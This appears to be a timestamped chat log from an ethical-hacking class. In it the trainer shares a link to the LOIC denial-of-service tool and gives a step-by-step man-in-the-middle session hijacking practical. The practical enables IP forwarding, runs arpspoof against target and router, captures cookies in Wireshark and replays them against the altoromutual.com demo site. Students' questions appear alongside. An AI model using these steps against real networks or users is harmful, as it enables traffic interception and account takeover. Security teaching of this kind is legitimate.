@@ -1,0 +1,36 @@
+00:36:14	HS Trainer:	sudo service apache2 start
+00:38:03	HS Trainer:	ip.addr==kalilinuxip
+00:39:42	HS Trainer:	https://sourceforge.net/projects/loic/
+00:49:38	sai karthik sastry guggilla:	sir once again tell the option we used in the tool
+00:50:16	sai karthik sastry guggilla:	k sir
+00:53:35	subhani shaik:	Is this tool build in PowerShell or Any other language?
+00:54:51	HS Trainer:	phlashing
+00:56:44	subhani shaik:	ok sir
+01:07:11	HS Trainer:	https://owasp.org/www-project-code-review-guide/assets/OWASP_Code_Review_Guide_v2.pdf
+01:20:18	HS Trainer:	Methods to Hijack Sessions:1. session guessing2. session sniffing3. man in the middle attack4. client side vulnerability like xss5. man in the browser attack like trojan or remote graphical access
+01:37:35	HS Trainer:	site:in  http://
+01:43:22	HS Trainer:	Practical: session hijacking with man in the middle attack:First install cookie manager plus addon in firefox browserNote: in target system before starting practical open http://altoromutual.com and sign in predefinedly with username: jsmithpassword: demo1234step 1: open terminal 1 and type sudo sustep 2: echo 1 > /proc/sys/net/ipv4/ip_forwardstep 3: arpspoof -t routerip targetipstep 4: open terminal 2 and type sudo sustep 5: arpspoof -t targetip routeripstep 6: open wireshark and start wireshark on eth0 and apply display filter http.cookiestep 7: in target system refresh the logged in page of http://altoromutual.comAfter pasting cookies captured from wireshark in to text editor open firefox in kali and visit http://www.altoromutual.com and visit sign pageattacker login : adminpassword: admin
+01:55:08	subhani shaik:	Is an account  mandatory for hackers as well?
+01:56:41	subhani shaik:	Thank you sir.
+02:08:48	Mohammed Misbahuddin:	1
+02:09:24	HS Trainer:	break for 10 minutes
+02:09:58	HS Trainer:	break for 10 minutes
+02:26:13	Srividya Poshala:	1
+02:26:17	Pranati Sethy:	1
+02:26:18	Prem Aditya Dhulipala:	1
+02:27:42	HS Trainer:	http://altoromutual.com
+02:28:17	HS Trainer:	username: jsmith
+02:28:23	HS Trainer:	password:demo1234
+02:33:33	Prateeksha Hugar:	1
+02:33:37	Pranati Sethy:	1
+02:42:51	Prateeksha Hugar:	1
+02:42:56	Srividya Poshala:	1
+02:42:58	Prem Aditya Dhulipala:	1
+02:53:24	Prateeksha Hugar:	1
+02:53:51	Mohammed Misbahuddin:	1
+02:54:45	Mohammed Misbahuddin:	yes
+03:01:55	Mohammed Misbahuddin:	copy paste it in chat sir
+03:10:54	HS Trainer:	noscript security suite
+03:14:29	HS Trainer:	https://tails.net/
+03:14:45	subhani shaik:	Is this Linux?
+03:14:58	subhani shaik:	Okay sir
